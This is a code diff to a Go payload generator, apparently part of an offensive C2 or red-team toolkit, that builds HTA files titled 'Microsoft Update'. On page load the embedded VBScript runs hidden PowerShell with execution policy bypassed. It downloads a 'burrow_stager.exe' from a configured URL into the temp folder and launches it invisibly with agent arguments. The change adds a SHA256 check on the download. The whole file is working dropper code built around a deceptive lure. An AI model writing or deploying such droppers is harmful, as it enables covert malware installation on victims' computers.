@@ -14,18 +14,16 @@ func generateHTA(cfg Config) ([]byte, error) {
 
 func generateHTADownload(cfg Config) ([]byte, error) {
 	args := buildAgentArgs(cfg)
-	dl := downloadURL(cfg)
+	dl := cfg.Download
 	template := `<html>
 <head><title>Microsoft Update</title></head>
 <script language="VBScript">
 Sub Window_OnLoad
-  Dim objShell, cmd, tmp, exe
+  Dim objShell, cmd
   Set objShell = CreateObject("WScript.Shell")
-  tmp = objShell.ExpandEnvironmentStrings("%%TEMP%%")
-  exe = tmp & "\burrow_stager.exe"
-  cmd = "powershell -ExecutionPolicy Bypass -NoProfile -NonInteractive -WindowStyle Hidden -Command ""[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;(New-Object Net.WebClient).DownloadFile('DL_URL',exe_file);Start-Process exe_file -ArgumentList '-c','AGENT_ARGS' -WindowStyle Hidden"""
+  cmd = "powershell -ExecutionPolicy Bypass -NoProfile -NonInteractive -WindowStyle Hidden -Command ""$p=$env:TEMP+'\burrow_stager.exe';[Net.ServicePointManager]::SecurityProtocol=[Net.SecurityProtocolType]::Tls12;(New-Object Net.WebClient).DownloadFile('DL_URL',$p);if (-not [String]::Equals((Get-FileHash -Algorithm SHA256 -LiteralPath $p).Hash,'DL_SHA256',[System.StringComparison]::OrdinalIgnoreCase)){Remove-Item -LiteralPath $p -Force;exit 1};Start-Process $p -ArgumentList '-c','AGENT_ARGS' -WindowStyle Hidden"""
   cmd = Replace(cmd, "DL_URL", "%s")
-  cmd = Replace(cmd, "exe_file", exe)
+  cmd = Replace(cmd, "DL_SHA256", "%s")
   cmd = Replace(cmd, "AGENT_ARGS", "%s")
   objShell.Run cmd, 0, False
   Window.Close
@@ -34,7 +32,7 @@ End Sub
 <body onload="Window_OnLoad"></body>
 </html>
 `
-	return []byte(fmt.Sprintf(template, dl, args)), nil
+	return []byte(fmt.Sprintf(template, dl, cfg.DownloadSHA256, args)), nil
 }
 
 func generateHTAEmbedded(cfg Config) ([]byte, error) {
